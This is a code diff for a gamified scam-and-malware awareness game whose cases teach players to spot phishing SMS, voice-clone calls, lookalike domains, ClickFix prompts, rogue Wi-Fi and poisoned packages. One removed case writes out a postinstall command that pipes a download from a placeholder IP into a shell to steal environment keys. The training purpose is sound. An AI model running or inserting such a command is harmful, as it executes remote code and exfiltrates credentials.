       <button class="hud-btn" onclick="setSkin('amber')">AMBER</button>
       <button class="hud-btn" onclick="setSkin('overdrive')">OVERDRIVE</button>
       <button class="hud-btn" onclick="setSkin('crimson')">CRIMSON</button>
       <button class="hud-btn" onclick="setSkin('gold')">GOLD</button>
     </div>
     <div style="display:flex;gap:8px;flex-wrap:wrap;">
-      <button class="hud-btn pro" onclick="openStoreModal()">PRO PASS ($9.99/MO) &amp; HINTS</button>
+      <button class="hud-btn" onclick="startFlythrough()">REPLAY 3D INTRO</button>
+      <button class="hud-btn pro" onclick="openStoreModal()">PRO PASS ($9.99/MO)</button>
       <button class="hud-btn" style="border-color:var(--green);color:var(--green);" onclick="window.open(TEAM_DRILL_URL,'_blank','noopener')">BOOK TEAM DRILL</button>
     </div>
   </section>
@@ -478,7 +546,7 @@
   <div class="case-card">
     <div class="case-header">
       <div class="case-title" id="case-title">Loading Case...</div>
-      <div style="font-family:var(--f-mono);font-size:12px;color:var(--gold);font-weight:800;" id="case-counter">CASE 1/3</div>
+      <div style="font-family:var(--f-mono);font-size:12px;color:var(--gold);font-weight:800;" id="case-counter">CASE 1/30</div>
     </div>
     <div class="rig-row">
       <span>RIG ENERGY: <strong id="rig-energy-txt" style="color:var(--cyan);">100%</strong></span>
@@ -489,9 +557,7 @@
     <div class="artifact-box" id="case-artifact"></div>
     <div class="gold-hint-box" id="gold-hint-box"></div>
     <div class="clues-box" id="clues-box"></div>
-
     <div class="tools-bar" id="tools-bar"></div>
-
     <div class="verdict-row">
       <button class="verdict-btn btn-lockdown" onclick="submitVerdict(true)">LOCKDOWN (THREAT)</button>
       <button class="verdict-btn btn-clear" onclick="submitVerdict(false)">CLEAR SIGNAL (SAFE)</button>
@@ -512,6 +578,51 @@
   </div>
 </div>
 
+<!-- DR. MAYA'S 8 COGNITIVE MINI-GAMES MODAL -->
+<div class="modal-backdrop" id="maya-modal">
+  <div class="modal-card" style="border-color:var(--gold);">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+      <h2 style="color:var(--gold);">DR. MAYA // <span style="color:#fff;" id="maya-game-title">COGNITIVE LAB</span></h2>
+      <button class="back-btn" onclick="closeMayaGame()">SKIP / CLOSE</button>
+    </div>
+    <p id="maya-game-desc" style="font-size:12.5px;color:var(--muted);margin-bottom:10px;"></p>
+    <div id="maya-game-body"></div>
+  </div>
+</div>
+
+<!-- 4K ASSET VAULT MODAL -->
+<div class="modal-backdrop" id="vault-modal">
+  <div class="modal-card" style="border-color:var(--cyan);">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+      <h2>LOCKLAND // <span style="color:var(--cyan);">4K ASSET VAULT</span></h2>
+      <button class="back-btn" onclick="closeModal('vault-modal')">CLOSE</button>
+    </div>
+    <p style="font-size:12px;color:var(--muted);font-family:var(--f-mono);">Instant client-side 4K UHD (3840×2160) PNG exports stamped with the LOCKLAND wordmark &amp; skyline.</p>
+    <div class="vault-grid">
+      <div class="vault-item">
+        <strong style="font-family:var(--f-disp);font-size:13px;color:var(--cyan);">4K SKYLINE BANNER (16:9)</strong>
+        <span style="font-size:11.5px;color:var(--muted);">3840×2160 YouTube / Website Hero</span>
+        <button class="hud-btn" onclick="export4KAsset('banner')">DOWNLOAD 4K PNG</button>
+      </div>
+      <div class="vault-item">
+        <strong style="font-family:var(--f-disp);font-size:13px;color:var(--purple);">4K VERTICAL REEL (9:16)</strong>
+        <span style="font-size:11.5px;color:var(--muted);">2160×3840 TikTok / IG / Shorts Cover</span>
+        <button class="hud-btn" onclick="export4KAsset('reel')">DOWNLOAD 4K PNG</button>
+      </div>
+      <div class="vault-item">
+        <strong style="font-family:var(--f-disp);font-size:13px;color:var(--gold);">4K APP EMBLEM (1:1)</strong>
+        <span style="font-size:11.5px;color:var(--muted);">2048×2048 Store &amp; Social Avatar</span>
+        <button class="hud-btn" onclick="export4KAsset('icon')">DOWNLOAD 4K PNG</button>
+      </div>
+      <div class="vault-item">
+        <strong style="font-family:var(--f-disp);font-size:13px;color:var(--green);">4K SOSH ID SCORECARD</strong>
+        <span style="font-size:11.5px;color:var(--muted);">3840×2160 Live Stats Collector Card</span>
+        <button class="hud-btn" onclick="export4KAsset('scorecard')">DOWNLOAD 4K PNG</button>
+      </div>
+    </div>
+  </div>
+</div>
+
 <!-- HOLOGRAPHIC SCORECARD MODAL -->
 <div class="modal-backdrop" id="scorecard-modal">
   <div class="modal-card">
@@ -520,11 +631,11 @@
     <div class="modal-stats">
       <div class="m-stat"><span>VAULT PROTECTED</span><strong id="sc-vault">$0</strong></div>
       <div class="m-stat"><span>DISTRICTS LIT</span><strong id="sc-districts">0/6</strong></div>
-      <div class="m-stat"><span>CASES SOLVED</span><strong id="sc-cases">0</strong></div>
+      <div class="m-stat"><span>CASES SOLVED</span><strong id="sc-cases">0/180</strong></div>
       <div class="m-stat"><span>RANK</span><strong id="sc-rank" style="color:var(--gold)">FIELD AGENT</strong></div>
     </div>
     <div style="display:flex;gap:10px;">
-      <button class="hud-btn" style="flex:1;padding:12px;" onclick="downloadScorecardPNG()">DOWNLOAD HOLOGRAPHIC PNG</button>
+      <button class="hud-btn" style="flex:1;padding:12px;" onclick="export4KAsset('scorecard')">DOWNLOAD 4K SCORECARD PNG</button>
       <button class="back-btn" onclick="closeModal('scorecard-modal')">CLOSE</button>
     </div>
   </div>
@@ -543,7 +654,7 @@
     </div>
     <div id="lb-status" style="font-family:var(--f-mono);font-size:11.5px;color:var(--green);margin-top:6px;"></div>
     <table class="lb-table">
-      <thead><tr><th>#</th><th>OPERATOR</th><th>VAULT</th><th>DISTRICTS</th></tr></thead>
+      <thead><tr><th>#</th><th>OPERATOR</th><th>VAULT</th><th>GRADE</th></tr></thead>
       <tbody id="lb-tbody"><tr><td colspan="4">Loading live standings...</td></tr></tbody>
     </table>
   </div>
@@ -585,12 +696,12 @@ const TEAM_DRILL_URL     = 'https://signaloverstaticmedia.com/';
 /* ================= CUSTOM ANIMATED SVG COMIC PORTRAITS ================= */
 function getHeroSVG(idx) {
   const palettes = [
-    ['#00f0ff', '#0055ff', '#0a192f'], // Vance
-    ['#b565ff', '#6d28d9', '#140c29'], // Devon
-    ['#ffd166', '#d97706', '#211608'], // Claire
-    ['#00ff9d', '#059669', '#062118'], // Kai
-    ['#38bdf8', '#0284c7', '#081b2e'], // Raj & Maya
-    ['#00f0ff', '#ffd166', '#0d1829']  // Full Squad
+    ['#00f0ff', '#0055ff', '#0a192f'], // Dir. Marcus Vance
+    ['#b565ff', '#6d28d9', '#140c29'], // Devon "Glitch" Cole
+    ['#ffd166', '#d97706', '#211608'], // Claire Bennett
+    ['#00ff9d', '#059669', '#062118'], // Kai Mercer
+    ['#38bdf8', '#0284c7', '#081b2e'], // Raj Patel & Dr. Maya
+    ['#00f0ff', '#ffd166', '#0d1829']  // Full SOSH Squad
   ];
   const [c1, c2, bg] = palettes[idx % 6];
   return `
@@ -601,306 +712,134 @@ function getHeroSVG(idx) {
       </linearGradient>
     </defs>
     <rect width="100" height="100" fill="${bg}"/>
-    <circle cx="50" cy="50" r="44" fill="none" stroke="${c1}" stroke-width="1.2" stroke-dasharray="6 4" class="svg-reticle" opacity="0.45"/>
+    <circle cx="50" cy="50" r="44" fill="none" stroke="${c1}" stroke-width="1.4" stroke-dasharray="6 4" class="svg-reticle" opacity="0.5"/>
     <g class="svg-hero-motion">
-      <path d="M18 96 C22 72 34 66 50 66 C66 66 78 72 82 96 Z" fill="url(#hg${idx})" stroke="#04070e" stroke-width="2.5"/>
-      <path d="M34 72 L50 86 L66 72" fill="none" stroke="#04070e" stroke-width="3"/>
-      <rect x="33" y="24" width="34" height="38" rx="14" fill="#1e293b" stroke="${c1}" stroke-width="2.2"/>
-      <path d="M31 35 Q50 18 69 35 L69 27 Q50 12 31 27 Z" fill="${c1}"/>
-      <polygon points="35,40 65,40 61,48 39,48" fill="${c1}" class="svg-visor-glow"/>
-      <line x1="42" y1="54" x2="58" y2="54" stroke="#e8f2ff" stroke-width="2.5" stroke-linecap="round"/>
+      <path d="M16 96 C20 70 33 65 50 65 C67 65 80 70 84 96 Z" fill="url(#hg${idx})" stroke="#03060d" stroke-width="2.5"/>
+      <path d="M34 72 L50 88 L66 72" fill="none" stroke="#03060d" stroke-width="3"/>
+      <rect x="32" y="22" width="36" height="40" rx="14" fill="#1e293b" stroke="${c1}" stroke-width="2.4"/>
+      <path d="M30 34 Q50 15 70 34 L70 25 Q50 9 30 25 Z" fill="${c1}"/>
+      <polygon points="35,39 65,39 61,48 39,48" fill="${c1}" class="svg-visor-glow"/>
+      <line x1="42" y1="54" x2="58" y2="54" stroke="#eaf3ff" stroke-width="2.5" stroke-linecap="round"/>
     </g>
   </svg>`;
 }
 
 function getBossSVG(idx) {
   const motifs = [
-    `<polygon points="36,38 46,44 36,48" fill="#ff2a5f"/><polygon points="64,38 54,44 64,48" fill="#ff2a5f"/>`, // Mimics
-    `<circle cx="42" cy="43" r="4.5" fill="#ff2a5f"/><circle cx="58" cy="43" r="4.5" fill="#ff2a5f"/>`, // Phantoms
-    `<rect x="36" y="40" width="28" height="6" fill="#ff2a5f"/>`, // Ledger
-    `<polyline points="34,43 42,37 50,47 58,37 66,43" fill="none" stroke="#ff2a5f" stroke-width="3"/>`, // Static
-    `<polygon points="50,34 62,43 50,52 38,43" fill="none" stroke="#ff2a5f" stroke-width="2.5"/><circle cx="50" cy="43" r="3" fill="#ff2a5f"/>`, // Architects
-    `<circle cx="50" cy="43" r="10" fill="none" stroke="#ff2a5f" stroke-width="2.5"/><circle cx="50" cy="43" r="4" fill="#ffd166"/>` // NULL Prime
+    `<polygon points="35,38 46,44 35,48" fill="#ff2a5f"/><polygon points="65,38 54,44 65,48" fill="#ff2a5f"/>`,
+    `<circle cx="42" cy="43" r="4.8" fill="#ff2a5f"/><circle cx="58" cy="43" r="4.8" fill="#ff2a5f"/>`,
+    `<rect x="35" y="40" width="30" height="6" fill="#ff2a5f"/>`,
+    `<polyline points="33,43 42,36 50,48 58,36 67,43" fill="none" stroke="#ff2a5f" stroke-width="3"/>`,
+    `<polygon points="50,33 63,43 50,53 37,43" fill="none" stroke="#ff2a5f" stroke-width="2.5"/><circle cx="50" cy="43" r="3" fill="#ff2a5f"/>`,
+    `<circle cx="50" cy="43" r="10.5" fill="none" stroke="#ff2a5f" stroke-width="2.6"/><circle cx="50" cy="43" r="4" fill="#ffd166"/>`
   ];
   return `
   <svg viewBox="0 0 100 100" width="100%" height="100%" xmlns="http://www.w3.org/2000/svg">
     <rect width="100" height="100" fill="#18050d"/>
-    <path d="M0 20 L100 20 M0 80 L100 80" stroke="#ff2a5f" stroke-width="0.8" opacity="0.25"/>
+    <path d="M0 22 L100 22 M0 78 L100 78" stroke="#ff2a5f" stroke-width="0.9" opacity="0.28"/>
     <g class="svg-boss-motion">
-      <path d="M16 96 L28 66 L50 74 L72 66 L84 96 Z" fill="#2b0917" stroke="#ff2a5f" stroke-width="2"/>
-      <polygon points="50,14 74,30 70,60 50,70 30,60 26,30" fill="#0d0308" stroke="#ff2a5f" stroke-width="2.5"/>
+      <path d="M15 96 L28 65 L50 74 L72 65 L85 96 Z" fill="#2b0917" stroke="#ff2a5f" stroke-width="2.2"/>
+      <polygon points="50,13 75,30 71,61 50,71 29,61 25,30" fill="#0c0207" stroke="#ff2a5f" stroke-width="2.6"/>
       <g class="svg-visor-glow">${motifs[idx % 6]}</g>
-      <path d="M40 58 L50 54 L60 58" fill="none" stroke="#ff2a5f" stroke-width="2"/>
+      <path d="M40 58 L50 54 L60 58" fill="none" stroke="#ff2a5f" stroke-width="2.2"/>
     </g>
   </svg>`;
 }
 
-/* ================= 6 DISTRICTS + 18 HANDCRAFTED CASES ================= */
+/* ================= 7 FORENSIC TOOLS ================= */
 const TOOLS = [
-  { id: 'xray', label: '[1] X-Ray', cost: 15 },
-  { id: 'link', label: '[2] Link',  cost: 20 },
-  { id: 'dir',  label: '[3] Dir',   cost: 25 },
-  { id: 'ai',   label: '[4] AI',    cost: 15 },
-  { id: 'geo',  label: '[5] Geo-IP',cost: 15 },
-  { id: 'rf',   label: '[6] RF/WiFi',cost: 15 },
-  { id: 'sand', label: '[7] Sandbox',cost: 15 }
+  { id: 'xray', label: '[1] X-Ray',   cost: 15 },
+  { id: 'link', label: '[2] Link',    cost: 20 },
+  { id: 'dir',  label: '[3] Dir',     cost: 25 },
+  { id: 'ai',   label: '[4] AI',      cost: 15 },
+  { id: 'geo',  label: '[5] Geo-IP',  cost: 15 },
+  { id: 'rf',   label: '[6] RF/WiFi', cost: 15 },
+  { id: 'sand', label: '[7] Sandbox', cost: 15 }
 ];
 
+/* ================= 6 DISTRICTS + FULL 180-CASE GENERATOR ================= */
 const DISTRICTS = [
-  {
-    id: 0, code: 'D-01', name: 'SUBURBIA GRID', zone: 'Home & Family',
-    division: 'THE MIMICS', hero: 'Dir. Marcus Vance',
-    desc: 'Parcel smishing, QR parking traps, and AI voice-clone family panic calls.',
-    cases: [
-      {
-        title: 'Urgent USPS Customs Hold SMS', risk: 10000, isThreat: true,
-        artifact: 'FROM: +63-918-442-0911\nMSG: "USPS: Your package #9400 is held. Pay $0.30 redelivery fee at usps-track-verify.top/pay within 2 hrs."',
-        heroLine: 'USPS never texts from foreign numbers. Fire [2] Link or [5] Geo-IP!',
-        bossLine: 'Just thirty cents, citizen. Hand over your card.',
-        hints: ['Run [2] Link or [5] Geo-IP.', 'Domain usps-track-verify.top was registered 4 hours ago.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          link: { text: 'STRONG SIGNAL: "usps-track-verify.top" is a brand-new credential skimmer.', red: true },
-          geo:  { text: 'STRONG SIGNAL: Originating SIM routed through offshore VoIP (+63).', red: true }
-        }
-      },
-      {
-        title: 'AI Voice-Clone "Grandma Bail" Call', risk: 12000, isThreat: true,
-        artifact: 'CALLER: Unknown Number\nAUDIO: "Mom, I crashed my car and broke my nose, police need $2,500 in gift cards right now, please do not hang up!"',
-        heroLine: 'Panic + gift cards = classic voice-clone scam. Hit [4] AI to check the voiceprint!',
-        bossLine: 'Sounds just like your family, does it not?',
-        hints: ['Fire [4] AI to inspect the voice waveform.', '96% synthetic voice-clone artifacts detected.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          ai:  { text: 'STRONG SIGNAL: 96% synthetic AI voice-clone spectral signature detected!', red: true },
-          geo: { text: 'STRONG SIGNAL: Call spoofed via overseas SIP trunk.', red: true }
-        }
-      },
-      {
-        title: 'Verified School District Weather Alert', risk: 8000, isThreat: false,
-        artifact: 'FROM: alerts@wcpss.net (SPF: PASS | DKIM: PASS)\nMSG: "2-Hour Delay tomorrow due to ice. Check official portal wcpss.net. No login required."',
-        heroLine: 'Verify headers with [1] X-Ray before pulling the alarm.',
-        bossLine: 'Lock down a real alert and watch the suburbs panic.',
-        hints: ['Run [1] X-Ray to check SPF/DKIM.', 'All cryptographic signatures PASS for official wcpss.net.', 'VERDICT: CLEAR SIGNAL (SAFE).'],
-        clues: {
-          xray: { text: 'STRONG SIGNAL: SPF, DKIM, and DMARC all PASS for official wcpss.net.', safe: true },
-          link: { text: 'STRONG SIGNAL: Verified government education domain.', safe: true }
-        }
-      }
-    ]
-  },
-  {
-    id: 1, code: 'D-02', name: 'NEON ARCADE', zone: 'Gaming & Youth',
-    division: 'THE PHANTOMS', hero: 'Devon "Glitch" Cole',
-    desc: 'Discord Nitro QR traps, Steam API hijackers, and trojan game mods.',
-    cases: [
-      {
-        title: 'Free 3-Month Discord Nitro QR', risk: 12000, isThreat: true,
-        artifact: 'DM from "NitroBot#0001": "You won 3 Months Nitro! Scan this QR code in your Discord mobile app to claim instantly!"',
-        heroLine: 'Scanning a Discord QR logs THEM into your account! Hit [7] Sandbox!',
-        bossLine: 'One quick scan and your whole server belongs to The Phantoms.',
-        hints: ['Run [7] Sandbox on the QR payload.', 'QR triggers Discord Remote Auth session hijack.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          sand: { text: 'STRONG SIGNAL: QR payload executes Discord Remote Auth token hijack!', red: true },
-          link: { text: 'STRONG SIGNAL: Exfiltrates auth token to phantom-grabber.ru.', red: true }
-        }
-      },
-      {
-        title: 'Unverified "FPS Booster" .EXE Mod', risk: 14000, isThreat: true,
-        artifact: 'FILE: UltraFPS_Unlocker_v9.exe (Password: 1234)\nMSG: "Disable Windows Defender first so the mod injects cleanly!"',
-        heroLine: 'Password-protected ZIP + "disable Defender" is textbook malware. Fire [7] Sandbox!',
-        bossLine: 'Double-click for 240 FPS... and say goodbye to your wallet.',
-        hints: ['Inspect the executable in [7] Sandbox.', 'Drops RedLine info-stealer targeting browser cookies.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          sand: { text: 'STRONG SIGNAL: Executable drops info-stealer targeting saved passwords & Steam tokens!', red: true }
-        }
-      },
-      {
-        title: 'Official Steam Guard Login Code', risk: 9000, isThreat: false,
-        artifact: 'FROM: noreply@steampowered.com (DKIM: PASS)\nMSG: "You requested a Steam Guard code from Raleigh, NC. Code: 8K4P2."',
-        heroLine: 'Check [1] X-Ray and [5] Geo-IP—local login requests with valid DKIM are clean.',
-        bossLine: 'Can you tell a real login from a Phantom trap?',
-        hints: ['Check [1] X-Ray and [5] Geo-IP.', 'Authentic Valve signature matching your local Raleigh IP.', 'VERDICT: CLEAR SIGNAL (SAFE).'],
-        clues: {
-          xray: { text: 'STRONG SIGNAL: Authentic Valve Corp cryptographic signature verified.', safe: true },
-          geo:  { text: 'STRONG SIGNAL: Session matches your local Raleigh, NC IP.', safe: true }
-        }
-      }
-    ]
-  },
-  {
-    id: 2, code: 'D-03', name: 'MERIDIAN ROW', zone: 'Banks & Vaults',
-    division: 'THE LEDGER', hero: 'Claire Bennett',
-    desc: 'Executive wire swaps, counterfeit PDF invoices, and BEC spoofs.',
-    cases: [
-      {
-        title: 'CFO Urgent Wire Routing Change', risk: 48500, isThreat: true,
-        artifact: 'FROM: cfo@meridian-holdlngs.com\nSUBJ: "CONFIDENTIAL — Wire $48,500 to new vendor account before 4PM. Do not call."',
-        heroLine: 'Look at "holdlngs"—that is a lowercase L instead of an I! Verify with [3] Dir!',
-        bossLine: 'The clock is ticking, accountant. Move the funds now.',
-        hints: ['Run [3] Dir to compare against the real company domain.', 'Lookalike homoglyph domain "meridian-holdlngs.com" detected.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          dir:  { text: 'STRONG SIGNAL: Real domain is meridian-holdings.com. "holdlngs" is a spoof!', red: true },
-          xray: { text: 'STRONG SIGNAL: Reply-To routes to external anonymous drop-box.', red: true }
-        }
-      },
-      {
-        title: 'Counterfeit Overdue PDF Invoice', risk: 22000, isThreat: true,
-        artifact: 'ATTACHMENT: Invoice_9941_FINAL.pdf.html\nMSG: "Sign in with your Microsoft 365 password to decrypt this overdue balance."',
-        heroLine: 'Double extension .pdf.html! Fire [2] Link to inspect the hidden form.',
-        bossLine: 'One password unlocks the entire Meridian ledger.',
-        hints: ['Fire [2] Link on the attachment.', 'HTML smuggling page harvesting Microsoft 365 credentials.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          link: { text: 'STRONG SIGNAL: HTML smuggling lure cloning Microsoft 365 login!', red: true }
-        }
-      },
-      {
-        title: 'Scheduled Quarterly Tax Receipt', risk: 15000, isThreat: false,
-        artifact: 'FROM: statements@irs-eftps.gov (SPF/DKIM: PASS)\nMSG: "Confirmation #88219: Scheduled Q4 EFTPS payment processed. No action needed."',
-        heroLine: 'Confirm with [1] X-Ray and [3] Dir. Clean .gov receipts ask for nothing.',
-        bossLine: 'Every dollar in Meridian Row passes through us eventually.',
-        hints: ['Run [1] X-Ray and [3] Dir.', 'Valid .gov certificate and registered federal EFTPS address.', 'VERDICT: CLEAR SIGNAL (SAFE).'],
-        clues: {
-          xray: { text: 'STRONG SIGNAL: Valid .gov certificate and clean DKIM signature.', safe: true },
-          dir:  { text: 'STRONG SIGNAL: Matches registered federal EFTPS notification address.', safe: true }
-        }
-      }
-    ]
-  },
-  {
-    id: 3, code: 'D-04', name: 'THE FIBER SPIRE', zone: 'Airwaves & Hardware',
-    division: 'THE STATIC', hero: 'Kai Mercer',
-    desc: 'Evil Twin cafe Wi-Fi, rogue ONTs, AirTag trackers, and BadUSB drops.',
-    cases: [
-      {
-        title: 'Open Cafe "Free_Airport_5G" Portal', risk: 18000, isThreat: true,
-        artifact: 'SSID: Free_Airport_5G (Unencrypted, -28 dBm)\nPORTAL: "Sign in with your Apple ID or Google password to unlock Wi-Fi."',
-        heroLine: 'Real Wi-Fi never asks for your Apple ID password. Sweep it with [6] RF/WiFi!',
-        bossLine: 'Connect to The Static. We sniff every packet you breathe.',
-        hints: ['Run [6] RF/WiFi to inspect the access point.', 'Evil Twin Wi-Fi Pineapple spoofing airport SSID from 10 ft away.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          rf:   { text: 'STRONG SIGNAL: Evil Twin Pineapple router spoofing airport SSID nearby!', red: true },
-          link: { text: 'STRONG SIGNAL: Captive portal harvests logins to 192.168.4.1.', red: true }
-        }
-      },
-      {
-        title: 'Unknown Bluetooth Tracker Following You', risk: 20000, isThreat: true,
-        artifact: 'ALERT: "Unknown AirTag detected traveling with you for 3 hours." MAC address rotating every 15 minutes.',
-        heroLine: 'Physical stalking vector! Sweep the BLE signal with [6] RF/WiFi!',
-        bossLine: 'We know where every SOSH operator sleeps.',
-        hints: ['Fire [6] RF/WiFi to triangulate the BLE beacon.', 'Unauthorized tracker hidden inside rear wheel well.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          rf: { text: 'STRONG SIGNAL: Unregistered BLE tracker broadcasting -35 dBm from vehicle exterior!', red: true }
-        }
-      },
-      {
-        title: 'WPA3 Enterprise Office Access Point', risk: 12000, isThreat: false,
-        artifact: 'SSID: SOSH-CORP-WPA3 (802.1X TLS Cert: Verified)\nSTATUS: Encrypted tunnel active, MAC matches building switch.',
-        heroLine: 'Verify the RF fingerprint with [6] RF/WiFi.',
-        bossLine: 'Static is everywhere—can you spot the clean frequency?',
-        hints: ['Run [6] RF/WiFi.', 'Valid WPA3-Enterprise certificate pinned to SOSH Fiber Spire.', 'VERDICT: CLEAR SIGNAL (SAFE).'],
-        clues: {
-          rf: { text: 'STRONG SIGNAL: Valid WPA3-Enterprise certificate pinned to SOSH Fiber Spire.', safe: true }
-        }
-      }
-    ]
-  },
-  {
-    id: 4, code: 'D-05', name: 'CLOUD CITADEL', zone: 'Data & AI',
-    division: 'THE ARCHITECTS', hero: 'Raj Patel & Dr. Maya',
-    desc: 'ClickFix fake CAPTCHAs, poisoned NPM packages, and AI deepfake traps.',
-    cases: [
-      {
-        title: 'Fake "Verify Human" PowerShell CAPTCHA', risk: 35000, isThreat: true,
-        artifact: 'POPUP: "To verify you are human: Press Win+R, press Ctrl+V, and hit Enter to run Cloudflare check."',
-        heroLine: 'Classic ClickFix! No real CAPTCHA ever asks you to run Win+R. Hit [7] Sandbox!',
-        bossLine: 'Paste the command, developer. Give The Architects your cloud keys.',
-        hints: ['Run [7] Sandbox on the clipboard payload.', 'Obfuscated PowerShell infostealer (LummaC2) detected.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          sand: { text: 'STRONG SIGNAL: Clipboard contains obfuscated PowerShell infostealer!', red: true },
-          ai:   { text: 'STRONG SIGNAL: Cloned Cloudflare Turnstile lure page.', red: true }
-        }
-      },
-      {
-        title: 'Typosquatted NPM Package "cloudf1are-sdk"', risk: 40000, isThreat: true,
-        artifact: 'PACKAGE: cloudf1are-sdk@1.0.4\nPOSTINSTALL: "curl -s http://185.220.x.x/env | sh" reading process.env AWS keys.',
-        heroLine: 'Notice the "1" in cloudf1are! Run [5] Geo-IP or [7] Sandbox!',
-        bossLine: 'One npm install and your entire production cluster is ours.',
-        hints: ['Fire [7] Sandbox or [5] Geo-IP.', 'Postinstall script exfiltrates AWS/Cloudflare API tokens.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          sand: { text: 'STRONG SIGNAL: Malicious postinstall hook exfiltrates .env secrets!', red: true },
-          geo:  { text: 'STRONG SIGNAL: C2 endpoint hosted on bulletproof offshore server.', red: true }
-        }
-      },
-      {
-        title: 'Signed GitHub Dependabot Security PR', risk: 18000, isThreat: false,
-        artifact: 'REPO: sosh/lockland-api | AUTHOR: dependabot[bot] (Verified)\nDIFF: Bumps lodash 4.17.20 -> 4.17.21 (Official NPM checksum match).',
-        heroLine: 'Verify the SHA-512 checksum in [7] Sandbox.',
-        bossLine: 'One poisoned package is all we need.',
-        hints: ['Run [7] Sandbox.', 'SHA-512 integrity hash matches official NPM registry.', 'VERDICT: CLEAR SIGNAL (SAFE).'],
-        clues: {
-          sand: { text: 'STRONG SIGNAL: SHA-512 integrity hash matches official NPM registry.', safe: true }
-        }
-      }
-    ]
-  },
-  {
-    id: 5, code: 'D-06', name: 'GLASS HARBOR', zone: "NULL's Stronghold",
-    division: 'NULL PRIME', hero: 'Full SOSH Squad',
-    desc: 'Synchronized zero-day raids, MFA fatigue bombs, and core vault assaults.',
-    cases: [
-      {
-        title: '3:00 AM MFA Fatigue Storm + Fake IT Call', risk: 75000, isThreat: true,
-        artifact: 'ALERT: 14 rapid MFA Push prompts on your phone.\nCALLER: "IT Helpdesk — just tap APPROVE on your screen to stop the glitch."',
-        heroLine: 'All hands on deck! MFA Fatigue ambush—run [4] AI and [5] Geo-IP. NEVER approve!',
-        bossLine: 'Just tap Approve, Commander. Give NULL Prime the keys to Lockland.',
-        hints: ['Run [4] AI and [5] Geo-IP.', 'Tor exit node login + 94% synthetic AI voice clone.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          geo: { text: 'STRONG SIGNAL: Login storm originating from Tor exit node!', red: true },
-          ai:  { text: 'STRONG SIGNAL: Caller voice shows 94% real-time AI deepfake artifacts!', red: true }
-        }
-      },
-      {
-        title: 'Rogue OAuth "SOSH-Admin-Sync" App', risk: 85000, isThreat: true,
-        artifact: 'PROMPT: "SOSH-Admin-Sync wants permission to Read All Mail, Export Contacts, and Manage DNS Rules."',
-        heroLine: 'Illicit consent grant! Check [2] Link and [3] Dir—SOSH never uses unverified OAuth apps.',
-        bossLine: 'No password needed when you grant us permanent API tokens.',
-        hints: ['Run [3] Dir or [2] Link.', 'Unverified third-party OAuth app registered to NULL relay.', 'VERDICT: LOCKDOWN (THREAT).'],
-        clues: {
-          dir:  { text: 'STRONG SIGNAL: App ID not in SOSH Directory—rogue OAuth consent trap!', red: true },
-          link: { text: 'STRONG SIGNAL: Redirect URI points to glass-harbor-relay.xyz.', red: true }
-        }
-      },
-      {
-        title: 'Hardware FIDO2 YubiKey Vault Rotation', risk: 50000, isThreat: false,
-        artifact: 'EVENT: Scheduled SOSH Vault Key Rotation\nAUTH: Physical FIDO2 USB Key touched locally by Dir. Vance. Zero external IPs.',
-        heroLine: 'Hardware-bound FIDO2 keys cannot be phished remotely. Verify with [1] X-Ray.',
-        bossLine: 'Lockland will fall eventually. We only need you to slip once.',
-        hints: ['Run [1] X-Ray and [5] Geo-IP.', 'Hardware attestation signed by physical FIDO2 key locally.', 'VERDICT: CLEAR SIGNAL (SAFE).'],
-        clues: {
-          xray: { text: 'STRONG SIGNAL: Hardware attestation signed by physical FIDO2 key.', safe: true },
-          geo:  { text: 'STRONG SIGNAL: 100% local physical console session.', safe: true }
-        }
-      }
-    ]
-  }
+  { id: 0, code: 'D-01', name: 'SUBURBIA GRID', zone: 'Home & Family', division: 'THE MIMICS', hero: 'Dir. Marcus Vance', desc: 'Parcel smishing, QR parking traps, and AI voice-clone family panic calls.', cases: [] },
+  { id: 1, code: 'D-02', name: 'NEON ARCADE', zone: 'Gaming & Youth', division: 'THE PHANTOMS', hero: 'Devon "Glitch" Cole', desc: 'Discord Nitro QR traps, Steam API hijackers, and trojan game mods.', cases: [] },
+  { id: 2, code: 'D-03', name: 'MERIDIAN ROW', zone: 'Banks & Vaults', division: 'THE LEDGER', hero: 'Claire Bennett', desc: 'Executive wire swaps, counterfeit PDF invoices, and BEC spoofs.', cases: [] },
+  { id: 3, code: 'D-04', name: 'THE FIBER SPIRE', zone: 'Airwaves & Hardware', division: 'THE STATIC', hero: 'Kai Mercer', desc: 'Evil Twin cafe Wi-Fi, rogue ONTs, AirTag trackers, and BadUSB drops.', cases: [] },
+  { id: 4, code: 'D-05', name: 'CLOUD CITADEL', zone: 'Data & AI', division: 'THE ARCHITECTS', hero: 'Raj Patel & Dr. Maya', desc: 'ClickFix fake CAPTCHAs, poisoned NPM packages, and AI deepfake traps.', cases: [] },
+  { id: 5, code: 'D-06', name: 'GLASS HARBOR', zone: "NULL's Stronghold", division: 'NULL PRIME', hero: 'Full SOSH Squad', desc: 'Synchronized zero-day raids, MFA fatigue bombs, and core vault assaults.', cases: [] }
 ];
+
